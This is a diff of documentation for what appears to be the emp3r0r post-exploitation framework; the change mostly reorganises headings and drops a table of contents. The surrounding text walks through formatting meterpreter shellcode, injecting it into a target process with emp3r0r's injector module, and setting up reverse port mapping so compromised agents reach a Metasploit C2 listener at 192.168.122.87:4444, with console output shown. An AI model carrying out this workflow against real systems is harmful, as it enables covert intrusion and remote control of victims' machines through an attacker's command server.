@@ -1,19 +1,6 @@
+# Shellcode loading
 
-<!-- vim-markdown-toc GFM -->
-
-* [Shellcode loading](#shellcode-loading)
-    * [Generate and format shellcode](#generate-and-format-shellcode)
-    * [Run shellcode loader in emp3r0r](#run-shellcode-loader-in-emp3r0r)
-* [Reverse port mapping](#reverse-port-mapping)
-    * [Understand how it works](#understand-how-it-works)
-    * [Set up port mapping in emp3r0r](#set-up-port-mapping-in-emp3r0r)
-    * [Load shellcode](#load-shellcode)
-
-<!-- vim-markdown-toc -->
-
-## Shellcode loading
-
-### Generate and format shellcode
+## Generate and format shellcode
 
 Take metasploit as an example, you can easily generate a (staged) shellcode for meterpreter with the following command:
 
@@ -37,7 +24,7 @@ $ xxd -i shellcode.bin | grep 0x | tr -d '[:space:]' | tr -d ',' | sed 's/0x/\\x
 
 Save `shellcode.txt` under `/tmp/emp3r0r/www` before using [injector](#run-shellcode-loader-in-emp3r0r) module.
 
-### Run shellcode loader in emp3r0r
+## Run shellcode loader in emp3r0r
 
 ```bash
 2021/01/12 16:27:02
@@ -71,9 +58,9 @@ native has successfully injected shellcode into target process
 emp3r0r (injector) >
 ```
 
-## Reverse port mapping
+# Reverse port mapping
 
-### Understand how it works
+## Understand how it works
 
 Here is a diagram:
 
@@ -85,8 +72,7 @@ metasploit C2's port gets mapped onto agent, thus making it available to every e
 
 If your emp3r0r C2 is using a different transport such as TOR/CDN, your meterpreter will be using them as well. And those agents who don't have internet access can connect to metasploit C2 via emp3r0r's auto proxy feature.
 
-### Set up port mapping in emp3r0r
-
+## Set up port mapping in emp3r0r
 Assuming metasploit is listening on `192.168.122.87:4444`, and we want it available on agent as `0.0.0.0:4444`
 
 ```bash
@@ -114,6 +100,6 @@ switch          reverse
 emp3r0r (port_fwd) > run
 ```
 
-### Load shellcode
+## Load shellcode
 
 It's the same process as [Run shellcode loader in emp3r0r](#run-shellcode-loader-in-emp3r0r)
